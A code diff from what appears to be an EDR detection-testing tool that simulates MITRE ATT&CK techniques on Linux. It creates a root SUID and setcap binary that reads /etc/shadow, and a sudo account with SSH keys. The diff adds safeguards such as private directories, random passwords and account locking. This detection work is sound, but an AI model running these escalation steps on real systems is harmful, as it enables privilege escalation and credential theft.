+        printf("Read %zu bytes of it (not shown).\n", count);
+        printf("\n[INFO] SUID binary successfully accessed privileged file.\n");
+        return 0;
+    } else {
+        printf("\n[FAILED] Could not open /etc/shadow: %s\n", strerror(errno));
+        printf("[INFO] SUID bit may not be set correctly or not running as root-owned binary.\n");
+        return 1;
+    }
+}
+"#;
 
 pub struct SuidBinary {}
 
@@ -460,7 +522,7 @@ impl AttackTechnique for SuidBinary {
         Technique {
             id: "T1548.001".to_string(),
             name: "SUID Binary Creation".to_string(),
-            description: "Performs REAL SUID binary creation to demonstrate privilege escalation. This technique creates an actual compiled C binary with privileged operations (reads /etc/shadow), sets the SUID bit to enable privilege escalation, and generates binary creation and SUID chmod telemetry that EDR/XDR systems will detect. Requires root privileges and includes comprehensive cleanup. This is a HIGH-RISK technique that creates actual privilege escalation vectors on the system.".to_string(),
+            description: "Performs REAL SUID binary creation to demonstrate privilege escalation. This technique creates an actual compiled C binary (opens /etc/shadow and reports only how much it read), sets the SUID bit and a file capability, and runs it, generating binary creation and SUID chmod telemetry that EDR/XDR systems will detect. The binary is made in a private 0700 directory, /tmp/signalbench_suid_test_<random>/, so no other user can run it. Requires root privileges and includes comprehensive cleanup.".to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -475,294 +537,17 @@ impl AttackTechnique for SuidBinary {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
     fn execute<'a>(&'a self, config: &'a TechniqueConfig, dry_run: bool) -> ExecuteFuture<'a> {
         Box::pin(async move {
-            let test_execution = config
-                .parameters
-                .get("test_execution")
-                .unwrap_or(&"true".to_string())
-                .to_lowercase()
-                == "true";
-
-            // Generate unique session ID for files
-            let session_id = format!("{}", chrono::Local::now().format("%Y%m%d_%H%M%S"));
-            let source_file = format!("/tmp/signalbench_suid_test_{session_id}.c");
-            let binary_file = "/tmp/signalbench_suid_test".to_string();
-
-            if dry_run {
-                info!("[DRY RUN] Would perform REAL SUID binary creation:");
-                info!("[DRY RUN] - Create C source: {source_file}");
-                info!("[DRY RUN] - Compile with gcc: gcc -o {binary_file} {source_file}");
-                info!("[DRY RUN] - Set SUID bit: chmod u+s {binary_file}");
-                info!("[DRY RUN] - Change ownership: chown root:root {binary_file}");
-                info!("[DRY RUN] - Verify SUID bit set (rws permissions)");
-                if test_execution {
-                    info!("[DRY RUN] - Test execution to demonstrate privilege escalation");
-                }
-                info!("[DRY RUN] - Would verify EUID from binary output -> [VERIFIED] + [CRITICAL] Privilege escalation VERIFIED, or [UNVERIFIED]");
-                return Ok(SimulationResult {
-                    technique_id: self.info().id,
-                    success: true,
-                    message:
-                        "DRY RUN: Would perform REAL SUID binary creation with privilege escalation"
-                            .to_string(),
-                    artifacts: vec![
-                        format!("source:{source_file}"),
-                        format!("binary:{binary_file}"),
-                    ],
-                    cleanup_required: false,
-                });
+            let mut artifacts = Vec::new();
+            match self.run(config, dry_run, &mut artifacts).await {
+                Ok(result) => Ok(result),
+                Err(e) => Err(undo_failed_run(self, &artifacts, e).await),
             }
-
-            // Check if running as root
-            let uid = unsafe { libc::geteuid() };
-            if uid != 0 {
-                warn!("This technique requires root privileges for REAL SUID binary creation");
-                return Err(
-                    "This technique requires root privileges. Run with sudo or as root user."
-                        .to_string(),
-                );
-            }
-
-            info!("Starting REAL SUID binary creation - This will be detected by security tools!");
-
-            // Create C source code with privileged operations
-            info!("Creating C source code: {source_file}");
-            let c_source_code = r#"/*
- * SignalBench SUID Test Binary - GoCortex.io
- * MITRE ATT&CK Technique: T1548.001 - SUID Binary Creation
- * FOR TESTING PURPOSES ONLY
- * 
- * This binary attempts to read /etc/shadow to demonstrate privilege escalation.
- */
-
-#include <stdio.h>
-#include <stdlib.h>
-#include <unistd.h>
-#include <errno.h>
-#include <string.h>
-
-int main() {
-    printf("=== SignalBench SUID Binary Test ===\n");
-    printf("Real UID: %d, Effective UID: %d\n", getuid(), geteuid());
-    printf("Real GID: %d, Effective GID: %d\n", getgid(), getegid());
-    
-    // Attempt to read /etc/shadow (requires root privileges)
-    FILE *shadow_file = fopen("/etc/shadow", "r");
-    
-    if (shadow_file != NULL) {
-        printf("\n[SUCCESS] Opened /etc/shadow - privilege escalation demonstrated!\n");
-        printf("Reading first line of /etc/shadow:\n");
-        
-        char buffer[256];
-        if (fgets(buffer, sizeof(buffer), shadow_file) != NULL) {
-            printf("  %s", buffer);
-        }
-        
-        fclose(shadow_file);
-        printf("\n[INFO] SUID binary successfully accessed privileged file.\n");
-        return 0;
-    } else {
-        printf("\n[FAILED] Could not open /etc/shadow: %s\n", strerror(errno));
-        printf("[INFO] SUID bit may not be set correctly or not running as root-owned binary.\n");
-        return 1;
-    }
-}
-"#;
-
-            // Write C source to file
-            let mut file = File::create(&source_file)
-                .map_err(|e| format!("Failed to create source file: {e}"))?;
-
-            file.write_all(c_source_code.as_bytes())
-                .map_err(|e| format!("Failed to write to source file: {e}"))?;
-
-            info!("[OK] Created C source file: {source_file}");
-
-            // Compile the C source code using gcc
-            info!("Compiling C source with gcc");
-            let compile_output = Command::new("gcc")
-                .args(["-o", &binary_file, &source_file])
-                .output()
-                .await
-                .map_err(|e| format!("Failed to execute gcc: {e}"))?;
-
-            if !compile_output.status.success() {
-                // Clean up source file
-                fs::remove_file(&source_file).ok();
-                let stderr = String::from_utf8_lossy(&compile_output.stderr);
-                return Err(format!("Compilation failed: {stderr}"));
-            }
-
-            info!("[OK] Binary compiled successfully: {binary_file}");
-
-            // Verify binary was created
-            if !Path::new(&binary_file).exists() {
-                fs::remove_file(&source_file).ok();
-                return Err(format!("Binary file was not created at {binary_file}"));
-            }
-
-            // Change ownership to root:root
-            info!("Changing ownership to root:root");
-            let status = Command::new("chown")
-                .args(["root:root", &binary_file])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to change ownership: {e}"))?;
-
-            if !status.success() {
-                // Clean up
-                fs::remove_file(&binary_file).ok();
-                fs::remove_file(&source_file).ok();
-                return Err("Failed to change ownership to root:root".to_string());
-            }
-
-            info!("[OK] Ownership changed to root:root");
-
-            // Set SUID bit
-            info!("Setting SUID bit (chmod u+s)");
-            let status = Command::new("chmod")
-                .args(["u+s", &binary_file])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to set SUID bit: {e}"))?;
-
-            if !status.success() {
-                // Clean up
-                fs::remove_file(&binary_file).ok();
-                fs::remove_file(&source_file).ok();
-                return Err("Failed to set SUID bit".to_string());
-            }
-
-            info!("[OK] SUID bit set on binary");
-
-            // Verify SUID bit is set
-            info!("Verifying SUID bit with ls -la");
-            let ls_output = Command::new("ls")
-                .args(["-la", &binary_file])
-                .output()
-                .await
-                .map_err(|e| format!("Failed to run ls: {e}"))?;
-
-            if ls_output.status.success() {
-                let ls_result = String::from_utf8_lossy(&ls_output.stdout);
-                info!("Binary permissions: {}", ls_result.trim());
-
-                // Check if 'rws' is present (SUID bit indicator)
-                if ls_result.contains("rws") {
-                    info!("[OK] SUID bit verified (rws permissions visible)");
-                } else {
-                    warn!("[FAIL] Warning: SUID bit may not be set correctly - 'rws' not found in permissions");
-                }
-            } else {
-                warn!("Could not verify SUID bit with ls");
-            }
-
-            // Additional verification with stat
-            let stat_output = Command::new("stat")
-                .args(["-c", "%a %A", &binary_file])
-                .output()
-                .await;
-
-            if let Ok(output) = stat_output {
-                if output.status.success() {
-                    let stat_result = String::from_utf8_lossy(&output.stdout);
-                    info!("Stat verification: {}", stat_result.trim());
-                }
-            }
-
-            // Post-escalation EUID verification via shared helpers: invoke the SUID binary
-            // and check whether it ran with Effective UID: 0 in its output.
-            info!("[T1548.001] Verifying EUID from SUID binary output");
-            let mut euid_result_1548_001 = verify_command(
-                "T1548.001",
-                &binary_file,
-                &[],
-                5000,
-                |stdout| {
-                    stdout.lines().any(|l| {
-                        l.split("Effective UID:")
-                            .nth(1)
-                            .and_then(|s| s.trim().parse::<u32>().ok())
-                            == Some(0)
-                    })
-                },
-            )
-            .await;
-            if euid_result_1548_001.verified {
-                euid_result_1548_001.evidence =
-                    "SUID binary ran with Effective UID: 0".to_string();
-            }
-            log_privesc_verification("T1548.001", &euid_result_1548_001);
-            let suid_verify_marker = if euid_result_1548_001.verified {
-                format!("[VERIFIED] {}", euid_result_1548_001.evidence)
-            } else {
-                format!("[UNVERIFIED] {}", euid_result_1548_001.evidence)
-            };
-
-            // Optional - Test execution
-            let mut test_result = String::new();
-            if test_execution {
-                info!("Testing SUID binary execution to demonstrate privilege escalation");
-
-                // Execute the SUID binary
-                let exec_output = Command::new(&binary_file).output().await;
-
-                match exec_output {
-                    Ok(output) => {
-                        let stdout = String::from_utf8_lossy(&output.stdout);
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-
-                        if output.status.success() {
-                            info!("[OK] SUID binary executed successfully");
-                            info!("Output:\n{stdout}");
-                            test_result = "\n  [OK] Test execution: SUCCESS - Privilege escalation demonstrated\n  \
-                                [OK] Binary successfully accessed /etc/shadow".to_string();
-                        } else {
-                            warn!("[FAIL] SUID binary execution failed");
-                            if !stderr.is_empty() {
-                                warn!("Error output: {stderr}");
-                            }
-                            test_result = "\n  [FAIL] Test execution: FAILED - Binary ran but could not access privileged file".to_string();
-                        }
-
-                        if !stdout.is_empty() {
-                            info!("Binary output: {stdout}");
-                        }
-                    }
-                    Err(e) => {
-                        warn!("[FAIL] Failed to execute SUID binary: {e}");
-                        test_result = format!("\n  [FAIL] Test execution: ERROR - {e}");
-                    }
-                }
-            }
-
-            let success_message = format!(
-                "Successfully performed REAL SUID binary creation:\n  \
-                [OK] Created C source file: {source_file}\n  \
-                [OK] Compiled binary with gcc: {binary_file}\n  \
-                [OK] Changed ownership to root:root\n  \
-                [OK] Set SUID bit (chmod u+s)\n  \
-                [OK] Verified SUID bit set (rws permissions)\n  \
-                [OK] Binary is now ACTIVE and can escalate privileges{test_result}\n  \
-                [OK] EUID verification: {suid_verify_marker}"
-            );
-
-            info!("{success_message}");
-
-            Ok(SimulationResult {
-                technique_id: self.info().id,
-                success: true,
-                message: success_message,
-                artifacts: vec![
-                    format!("source:{source_file}"),
-                    format!("binary:{binary_file}"),
-                ],
-                cleanup_required: true,
-            })
         })
     }
 
@@ -775,106 +560,291 @@ int main() {
             }
 
             info!("Starting comprehensive SUID binary cleanup");
-
-            let mut source_file: Option<String> = None;
-            let mut binary_file: Option<String> = None;
-
-            // Parse artifacts
-            for artifact in artifacts {
-                if artifact.starts_with("source:") {
-                    source_file = Some(artifact.trim_start_matches("source:").to_string());
-                } else if artifact.starts_with("binary:") {
-                    binary_file = Some(artifact.trim_start_matches("binary:").to_string());
-                }
-            }
-
-            // Remove SUID bit first (safety measure)
-            if let Some(binary) = &binary_file {
+            // The binary's bits come off first (safety measure), then its
+            // directory goes; one left behind makes the cleanup an Err
+            // (val110 G-1 audit).
+            if let Some(binary) = artifacts.iter().find_map(|a| a.strip_prefix("binary:")) {
                 if Path::new(binary).exists() {
                     info!("Removing SUID bit from binary: {binary}");
-                    let status = Command::new("chmod").args(["u-s", binary]).status().await;
-
-                    match status {
+                    match Command::new("chmod").args(["u-s", binary]).status().await {
                         Ok(status) if status.success() => {
                             info!("[OK] Removed SUID bit from {binary}");
                         }
+                        Ok(_) => warn!("[FAIL] Failed to remove SUID bit from {binary}"),
+                        Err(e) => warn!("[FAIL] Error removing SUID bit: {e}"),
+                    }
+
+                    // Remove the setcap capability set during execute()
+                    info!("Removing setcap capability from binary: {binary}");
+                    match Command::new("setcap").args(["-r", binary]).status().await {
+                        Ok(status) if status.success() => {
+                            info!("[OK] Removed setcap capability from {binary}");
+                        }
                         Ok(_) => {
-                            warn!("[FAIL] Failed to remove SUID bit from {binary}");
+                            warn!("[FAIL] Failed to remove setcap capability from {binary} (may not have had one)");
                         }
-                        Err(e) => {
-                            warn!("[FAIL] Error removing SUID bit: {e}");
-                        }
+                        Err(e) => warn!("setcap not available for cleanup: {e}"),
                     }
-
-                    // Verify SUID bit removed
-                    let ls_output = Command::new("ls").args(["-la", binary]).output().await;
-
-                    if let Ok(output) = ls_output {
-                        if output.status.success() {
-                            let ls_result = String::from_utf8_lossy(&output.stdout);
-                            if !ls_result.contains("rws") {
-                                info!("[OK] Verified: SUID bit successfully removed (no 'rws' in permissions)");
-                            } else {
-                                warn!("[FAIL] Warning: SUID bit may still be set");
-                            }
-                        }
-                    }
-                } else {
-                    info!("  Binary {binary} does not exist (already removed)");
                 }
             }
-
-            // Delete the binary file
-            if let Some(binary) = &binary_file {
-                info!("Deleting binary file: {binary}");
-                if Path::new(binary).exists() {
-                    match fs::remove_file(binary) {
-                        Ok(_) => {
-                            info!("[OK] Removed binary file: {binary}");
-
-                            // Verify removal
-                            if !Path::new(binary).exists() {
-                                info!("[OK] Verified: binary file successfully deleted");
-                            } else {
-                                warn!("[FAIL] Warning: binary file still exists after deletion");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("[FAIL] Failed to remove binary file {binary}: {e}");
-                        }
-                    }
-                } else {
-                    info!("  Binary file {binary} does not exist (already removed)");
-                }
-            }
-
-            // Delete the source file
-            if let Some(source) = &source_file {
-                info!("Deleting source file: {source}");
-                if Path::new(source).exists() {
-                    match fs::remove_file(source) {
-                        Ok(_) => {
-                            info!("[OK] Removed source file: {source}");
-
-                            // Verify removal
-                            if !Path::new(source).exists() {
-                                info!("[OK] Verified: source file successfully deleted");
-                            } else {
-                                warn!("[FAIL] Warning: source file still exists after deletion");
-                            }
-                        }
-                        Err(e) => {
-                            warn!("[FAIL] Failed to remove source file {source}: {e}");
-                        }
-                    }
-                } else {
-                    info!("  Source file {source} does not exist (already removed)");
-                }
-            }
-
+            let dirs: Vec<&str> = artifacts.iter().filter_map(|a| a.strip_prefix("dir:")).collect();
+            remove_artifacts(&dirs)
+                .map_err(|e| format!("SUID binary directory not removed: {e}"))?;
             info!("[OK] Comprehensive SUID binary cleanup completed");
             Ok(())
         })
+    }
+}
+
+impl SuidBinary {
+    async fn run(
+        &self,
+        config: &TechniqueConfig,
+        dry_run: bool,
+        artifacts: &mut Vec<String>,
+    ) -> Result<SimulationResult, String> {
+        let test_execution = config
+            .parameters
+            .get("test_execution")
+            .is_none_or(|v| v.to_lowercase() == "true");
+        let base = "/tmp/signalbench_suid_test";
+
+        if dry_run {
+            let dir = format!("{base}_<random>");
+            info!("[DRY RUN] Would perform REAL SUID binary creation in a private directory {dir} (0700):");
+            info!("[DRY RUN] - Create C source: {dir}/signalbench_suid_test.c");
+            info!("[DRY RUN] - Compile with gcc: gcc -o {dir}/signalbench_suid_test {dir}/signalbench_suid_test.c");
+            info!("[DRY RUN] - Set SUID bit: chmod u+s {dir}/signalbench_suid_test");
+            info!("[DRY RUN] - Change ownership: chown root:root {dir}/signalbench_suid_test");
+            info!("[DRY RUN] - Verify SUID bit set (rws permissions)");
+            if test_execution {
+                info!("[DRY RUN] - Test execution to demonstrate privilege escalation");
+            }
+            info!("[DRY RUN] - Would verify EUID from binary output -> [VERIFIED] + [CRITICAL] Privilege escalation VERIFIED, or [UNVERIFIED]");
+            return Ok(SimulationResult {
+                technique_id: self.info().id,
+                success: true,
+                message: "DRY RUN: Would perform REAL SUID binary creation with privilege escalation"
+                    .to_string(),
+                artifacts: vec![format!("dir:{base}")],
+                cleanup_required: false,
+            });
+        }
+
+        // Check if running as root
+        let uid = unsafe { libc::geteuid() };
+        if uid != 0 {
+            warn!("This technique requires root privileges for REAL SUID binary creation");
+            return Err(
+                "This technique requires root privileges. Run with sudo or as root user."
+                    .to_string(),
+            );
+        }
+
+        info!("Starting REAL SUID binary creation - This will be detected by security tools!");
+
+        // A setuid-root program at a fixed, open path was everyone's to run
+        // for as long as the run lasted: it is made where only root can go.
+        let dir = private_run_dir(base)?;
+        list_change(artifacts, format!("dir:{dir}"));
+        let source_file = format!("{dir}/signalbench_suid_test.c");
+        let binary_file = format!("{dir}/signalbench_suid_test");
+
+        // Create C source code with privileged operations
+        info!("Creating C source code: {source_file}");
+        write_private(&source_file, SUID_TEST_SOURCE)
+            .map_err(|e| format!("Failed to create source file: {e}"))?;
+        info!("[OK] Created C source file: {source_file}");
+
+        // Compile the C source code using gcc
+        info!("Compiling C source with gcc");
+        list_change(artifacts, format!("binary:{binary_file}"));
+        let compile_output = Command::new("gcc")
+            .args(["-o", &binary_file, &source_file])
+            .output()
+            .await
+            .map_err(|e| format!("Failed to execute gcc: {e}"))?;
+        if !compile_output.status.success() {
+            let stderr = String::from_utf8_lossy(&compile_output.stderr);
+            return Err(format!("Compilation failed: {stderr}"));
+        }
+        if !Path::new(&binary_file).exists() {
+            return Err(format!("Binary file was not created at {binary_file}"));
+        }
+        info!("[OK] Binary compiled successfully: {binary_file}");
+
+        // Change ownership to root:root
+        info!("Changing ownership to root:root");
+        let status = Command::new("chown")
+            .args(["root:root", &binary_file])
+            .status()
+            .await
+            .map_err(|e| format!("Failed to change ownership: {e}"))?;
+        if !status.success() {
+            return Err("Failed to change ownership to root:root".to_string());
+        }
+        info!("[OK] Ownership changed to root:root");
+
+        // Set SUID bit
+        info!("Setting SUID bit (chmod u+s)");
+        let status = Command::new("chmod")
+            .args(["u+s", &binary_file])
+            .status()
+            .await
+            .map_err(|e| format!("Failed to set SUID bit: {e}"))?;
+        if !status.success() {
+            return Err("Failed to set SUID bit".to_string());
+        }
+        info!("[OK] SUID bit set on binary");
+
+        // Verify SUID bit is set
+        info!("Verifying SUID bit with ls -la");
+        let mut suid_seen = Err("ls did not show it".to_string());
+        match Command::new("ls").args(["-la", &binary_file]).output().await {
+            Ok(output) if output.status.success() => {
+                let ls_result = String::from_utf8_lossy(&output.stdout);
+                info!("Binary permissions: {}", ls_result.trim());
+                // Check if 'rws' is present (SUID bit indicator)
+                if ls_result.contains("rws") {
+                    info!("[OK] SUID bit verified (rws permissions visible)");
+                    suid_seen = Ok(());
+                } else {
+                    warn!("[FAIL] Warning: SUID bit may not be set correctly - 'rws' not found in permissions");
+                }
+            }
+            _ => warn!("Could not verify SUID bit with ls"),
+        }
+
+        // Additional verification with stat
+        if let Ok(output) = Command::new("stat").args(["-c", "%a %A", &binary_file]).output().await {
+            if output.status.success() {
+                let stat_result = String::from_utf8_lossy(&output.stdout);
+                info!("Stat verification: {}", stat_result.trim());
+            }
+        }
+
+        // Modern-distro alternative to SUID: file capabilities. Many
+        // current distros restrict or flag SUID bits, so real privilege
+        // escalation increasingly favours `setcap` on a binary instead
+        // of (or alongside) the SUID bit itself.
+        info!("Setting file capability (setcap cap_dac_read_search+ep) as SUID alternative");
+        let setcap_done = match Command::new("setcap")
+            .args(["cap_dac_read_search+ep", &binary_file])
+            .status()
+            .await
+        {
+            Ok(status) if status.success() => {
+                info!("[OK] setcap cap_dac_read_search+ep set on binary");
+                if let Ok(output) = Command::new("getcap").arg(&binary_file).output().await {
+                    if output.status.success() {
+                        let getcap_result = String::from_utf8_lossy(&output.stdout);
+                        info!("Capability verification: {}", getcap_result.trim());
+                    }
+                }
+                Ok(())
+            }
+            Ok(status) => Err(format!("setcap: {status} (the filesystem may have no file capabilities)")),
+            Err(e) => Err(format!("setcap not run: {e}")),
+        };
+        if let Err(e) = &setcap_done {
+            warn!("[FAIL] {e}");
+        }
+
+        // Post-escalation EUID verification via shared helpers: invoke the SUID binary
+        // and check whether it ran with Effective UID: 0 in its output.
+        info!("[T1548.001] Verifying EUID from SUID binary output");
+        let mut euid_result_1548_001 = verify_command(
+            "T1548.001",
+            &binary_file,
+            &[],
+            5000,
+            |stdout| {
+                stdout.lines().any(|l| {
+                    l.split("Effective UID:")
+                        .nth(1)
+                        .and_then(|s| s.trim().parse::<u32>().ok())
+                        == Some(0)
+                })
+            },
+        )
+        .await;
+        if euid_result_1548_001.verified {
+            euid_result_1548_001.evidence = "SUID binary ran with Effective UID: 0".to_string();
+        }
+        // Run as root, a SUID binary always reports Effective UID 0: that
+        // is a baseline, not an escalation (val110 PKC-20).
+        let was_root_1548_001 = unsafe { libc::geteuid() } == 0;
+        log_privesc_verification_with_baseline(
+            "T1548.001",
+            &euid_result_1548_001,
+            was_root_1548_001,
+        );
+        let suid_verify_marker = privesc_marker(&euid_result_1548_001, was_root_1548_001);
+
+        // Optional - Test execution
+        let mut test_result = String::new();
+        if test_execution {
+            info!("Testing SUID binary execution to demonstrate privilege escalation");
+
+            // Execute the SUID binary
+            match Command::new(&binary_file).output().await {
+                Ok(output) => {
+                    let stdout = String::from_utf8_lossy(&output.stdout);
+                    let stderr = String::from_utf8_lossy(&output.stderr);
+
+                    if output.status.success() {
+                        info!("[OK] SUID binary executed successfully");
+                        test_result = "\n  [OK] Test execution: SUCCESS - Privilege escalation demonstrated\n  \
+                            [OK] Binary successfully accessed /etc/shadow (contents not shown)".to_string();
+                    } else {
+                        warn!("[FAIL] SUID binary execution failed");
+                        if !stderr.is_empty() {
+                            warn!("Error output: {stderr}");
+                        }
+                        test_result = "\n  [FAIL] Test execution: FAILED - Binary ran but could not access privileged file".to_string();
+                    }
+
+                    if !stdout.is_empty() {
+                        info!("Binary output: {stdout}");
+                    }
+                }
+                Err(e) => {
+                    warn!("[FAIL] Failed to execute SUID binary: {e}");
+                    test_result = format!("\n  [FAIL] Test execution: ERROR - {e}");
+                }
+            }
+        }
+
+        let success_message = format!(
+            "Successfully performed REAL SUID binary creation:\n  \
+            [OK] Created C source file: {source_file}\n  \
+            [OK] Compiled binary with gcc: {binary_file}\n  \
+            [OK] Changed ownership to root:root\n  \
+            [OK] Set SUID bit (chmod u+s)\n  \
+            {}\n  \
+            {}\n  \
+            [OK] Only root can reach the binary (its directory is 0700){test_result}\n  \
+            EUID verification: {suid_verify_marker}",
+            step_line("Verified SUID bit set (rws permissions)", &suid_seen),
+            step_line("Set setcap cap_dac_read_search+ep (SUID alternative)", &setcap_done),
+        );
+        info!("{success_message}");
+
+        Ok(SimulationResult {
+            technique_id: self.info().id,
+            success: true,
+            message: success_message,
+            artifacts: artifacts.clone(),
+            cleanup_required: true,
+        })
+    }
+}
+
+/// A step's line in a result: what was done, or that it was not and why.
+fn step_line(step: &str, done: &Result<(), String>) -> String {
+    match done {
+        Ok(()) => format!("[OK] {step}"),
+        Err(why) => format!("[FAIL] {step}: {why}"),
     }
 }
 
@@ -886,7 +856,7 @@ impl AttackTechnique for LocalAccountCreation {
         Technique {
             id: "T1136.001".to_string(),
             name: "Local Account Creation".to_string(),
-            description: "Creates REAL local user accounts with sudo access, password, SSH keys, and proper home directory setup. This technique creates persistent privileged accounts on the system and requires root privileges. WARNING: This creates actual system accounts that persist until cleaned up.".to_string(),
+            description: "Creates REAL local user accounts with sudo access, password, SSH keys, and proper home directory setup. The password is random per run unless one is given, and the account is locked with usermod -L right after it is set, so nothing can log in as it. This technique creates persistent privileged accounts on the system and requires root privileges. WARNING: This creates actual system accounts that persist until cleaned up.".to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
                 TechniqueParameter {
@@ -897,9 +867,9 @@ impl AttackTechnique for LocalAccountCreation {
                 },
                 TechniqueParameter {
                     name: "password".to_string(),
-                    description: "Password for the new account".to_string(),
+                    description: "Password for the new account (default: a random per-run password, never logged; the account is locked either way)".to_string(),
                     required: false,
-                    default: Some("password".to_string()),
+                    default: None,
                 },
             ],
             detection: "Monitor for new user account creation, changes to /etc/passwd, /etc/shadow, unusual useradd/usermod commands, SSH key generation, and sudo group modifications".to_string(),
@@ -907,6 +877,7 @@ impl AttackTechnique for LocalAccountCreation {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -917,11 +888,13 @@ impl AttackTechnique for LocalAccountCreation {
                 .get("username")
                 .unwrap_or(&"signalbench_test".to_string())
                 .clone();
-            let password = config
-                .parameters
-                .get("password")
-                .unwrap_or(&"password".to_string())
-                .clone();
+            // val110 PKC-04: the published default 'password' plus sudo and no
+            // expiry made the account an SSH-password route to root for the
+            // whole run (and for good after an interrupt or --no-cleanup).
+            let password = account_password(config.parameters.get("password"));
+            if !plain_account_name(&username) {
+                return Err(format!("username {username:?} is not a plain account name"));
+            }
 
             if dry_run {
                 info!("[DRY RUN] Would create REAL user account: {username}");
@@ -958,273 +931,405 @@ impl AttackTechnique for LocalAccountCreation {
                 }
             }
 
+            // A home that is there already is someone's: cleanup would remove it
+            // with the account.
+            let home = format!("/home/{username}");
+            if fs::symlink_metadata(&home).is_ok() {
+                return Err(format!("{home} already exists: nothing changed"));
+            }
+
+            // shadow-utils rewrites its /etc/*- backups on every account
+            // command; save them first so cleanup can put them back.
+            let backups = match save_shadow_backups(SHADOW_UTILS_BACKUPS) {
+                Ok(dir) => Some(dir),
+                Err(e) => {
+                    warn!("Could not save the /etc/*- shadow-utils backups: {e}");
+                    None
+                }
+            };
+            // Puts them back when the run fails; "" or what to add to the Err.
+            let put_back = |backups: &Option<String>| -> String {
+                match backups.as_deref().map(put_back_shadow_backups) {
+                    Some(Err(e)) => format!("; shadow-utils backups not put back: {e}"),
+                    _ => String::new(),
+                }
+            };
+
             // Create user account with home directory
             info!("Creating user account {username} with home directory");
-            let status = Command::new("useradd")
-                .args(["-m", "-s", "/bin/bash", &username])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to execute useradd command: {e}"))?;
-
-            if !status.success() {
-                return Err(format!("Failed to create user account {username}"));
+            run_record::register(format!("user:{username}"));
+            if let Some(dir) = &backups {
+                run_record::register(format!("shadow_backups:{dir}"));
+            }
+            let failure = match unused_uid(&AccountTools::system()).await.map(|uid| uid.to_string()) {
+                Ok(uid) => match Command::whole("useradd")
+                    .args(["-m", "-s", "/bin/bash", "-u", &uid, &username])
+                    .limit(std::time::Duration::from_secs(60))
+                    .status()
+                    .await
+                {
+                    Ok(status) if status.success() => None,
+                    Ok(status) => Some(format!("Failed to create user account {username} ({status})")),
+                    Err(e) => Some(format!("Failed to execute useradd command: {e}")),
+                },
+                Err(e) => Some(e),
+            };
+            if let Some(mut e) = failure {
+                // useradd that failed late, or was killed by the Ctrl-C this
+                // Err comes from, may have made the account all the same.
+                let tools = AccountTools::system();
+                let mut gone = true;
+                if account_listed(&tools.passwd_file, &username).unwrap_or(false) {
+                    e = match cleanup_scope(remove_account(&tools, &username)).await {
+                        Ok(()) => format!("{e}; the account it had made was removed"),
+                        Err(r) => {
+                            gone = false;
+                            format!("{e}; removing {username} failed: {r}")
+                        }
+                    };
+                }
+                let left = put_back(&backups);
+                if gone && left.is_empty() {
+                    run_record::undone();
+                }
+                return Err(format!("{e}{left}"));
             }
             info!("[OK] User account {username} created successfully");
 
-            // Set password for the account
-            info!("Setting password for {username}");
-            let chpasswd_input = format!("{username}:{password}");
-            let mut child = Command::new("chpasswd")
-                .stdin(std::process::Stdio::piped())
-                .spawn()
-                .map_err(|e| format!("Failed to spawn chpasswd: {e}"))?;
-
-            if let Some(mut stdin) = child.stdin.take() {
-                use tokio::io::AsyncWriteExt;
-                stdin.write_all(chpasswd_input.as_bytes()).await.ok();
-            }
-
-            let status = child
-                .wait()
-                .await
-                .map_err(|e| format!("Failed to set password: {e}"))?;
-
-            if !status.success() {
-                // Clean up the created user
-                let _ = Command::new("userdel")
-                    .args(["-r", &username])
-                    .status()
-                    .await;
-                return Err(format!("Failed to set password for {username}"));
-            }
-            info!("[OK] Password set for {username}");
-
-            // Add user to sudo/wheel group
-            info!("Adding {username} to sudo group");
-
-            // Try sudo group first (Debian/Ubuntu), then wheel (RedHat/CentOS)
-            let mut sudo_added = false;
-            for group in &["sudo", "wheel"] {
-                let status = Command::new("usermod")
-                    .args(["-aG", group, &username])
-                    .status()
-                    .await;
-
-                if let Ok(status) = status {
-                    if status.success() {
-                        info!("[OK] Added {username} to {group} group for sudo access");
-                        sudo_added = true;
-                        break;
+            // From here the account exists: any step that fails removes it
+            // before execute returns.
+            match self.set_up_account(&username, &password).await {
+                Ok(message) => {
+                    let mut artifacts = vec![format!("user:{username}")];
+                    if let Some(dir) = backups {
+                        artifacts.push(format!("shadow_backups:{dir}"));
                     }
+                    Ok(SimulationResult {
+                        technique_id: self.info().id,
+                        success: true,
+                        message,
+                        artifacts,
+                        cleanup_required: true,
+                    })
+                }
+                Err(e) => {
+                    let removed =
+                        cleanup_scope(remove_account(&AccountTools::system(), &username)).await;
+                    let gone = removed.is_ok();
+                    let e = match removed {
+                        Ok(()) => format!("{e}; account {username} removed"),
+                        Err(r) => format!("{e}; removing {username} failed: {r}"),
+                    };
+                    let left = put_back(&backups);
+                    if gone && left.is_empty() {
+                        run_record::undone();
+                    }
+                    Err(format!("{e}{left}"))
                 }
             }
-
-            if !sudo_added {
-                warn!("Could not add user to sudo/wheel group - may not have sudo access");
-            }
-
-            // Generate SSH key pair
-            info!("Generating SSH key pair for {username}");
-            let home_dir = format!("/home/{username}");
-            let ssh_dir = format!("{home_dir}/.ssh");
-
-            // Create .ssh directory
-            let status = Command::new("mkdir")
-                .args(["-p", &ssh_dir])
-                .status()
-                .await
-                .map_err(|e| format!("Failed to create .ssh directory: {e}"))?;
-
-            if !status.success() {
-                warn!("Failed to create .ssh directory");
-            } else {
-                // Generate SSH key pair
-                let ssh_key_path = format!("{ssh_dir}/id_rsa");
-                let status = Command::new("ssh-keygen")
-                    .args([
-                        "-t",
-                        "rsa",
-                        "-b",
-                        "2048",
-                        "-f",
-                        &ssh_key_path,
-                        "-N",
-                        "",
-                        "-C",
-                        &format!("{username}@signalbench_test"),
-                    ])
-                    .status()
-                    .await
-                    .map_err(|e| format!("Failed to generate SSH keys: {e}"))?;
-
-                if status.success() {
-                    info!("[OK] SSH key pair generated at {ssh_key_path}");
-                } else {
-                    warn!("Failed to generate SSH keys");
-                }
-            }
-
-            // Set proper permissions
